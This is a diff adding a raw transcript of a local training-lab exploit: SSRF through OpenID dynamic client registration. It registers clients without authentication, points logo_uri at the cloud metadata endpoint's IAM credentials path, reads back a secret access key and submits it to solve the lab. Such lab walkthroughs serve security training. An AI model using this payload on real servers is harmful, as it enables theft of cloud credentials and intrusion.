@@ -1,0 +1,26 @@
+﻿SSRF via OpenID dynamic client registration — raw transcript (local lab, verified)
+
+  oauth service :4100 (oauth.lvh.me)  blog :4100 (blog.lvh.me)  one process, Host-routed
+
+--- STEP 1: OIDC discovery ---
+GET /.well-known/openid-configuration
+-> 200 {"registration_endpoint": "http://oauth.lvh.me:4100/reg", ...}
+
+--- STEP 2: dynamic client registration (NO authentication) ---
+POST /reg {"redirect_uris": ["https://example.com"]}
+-> 201 {"client_id": "2a700373147f7035", ...}
+
+--- STEP 3: logo_uri fetched SERVER-SIDE (OOB probe) ---
+POST /reg {"redirect_uris": [...], "logo_uri": "http://blog.lvh.me:4100/"}
+-> 201 client_id=f2dbf1f9bfefa70d
+GET /client/f2dbf1f9bfefa70d/logo -> 200 (server fetched our URL)
+
+--- STEP 4: SSRF to the cloud metadata endpoint ---
+POST /reg {"logo_uri": "http://169.254.169.254/latest/meta-data/iam/security-credentials/admin/"}
+-> 201 client_id=103946a1a8211994
+GET /client/103946a1a8211994/logo
+-> 200 {"SecretAccessKey": "wJalrXUtnFEMI-K7MDENG-bPxRiCY-EXAMPLEKEY", ...}
+
+--- STEP 5: submit ---
+POST /submit-solution answer=wJalrXUtnFEMI-K7MDENG-bPxRiCY-EXAMPLEKEY
+-> 200 Congratulations, you solved the lab!
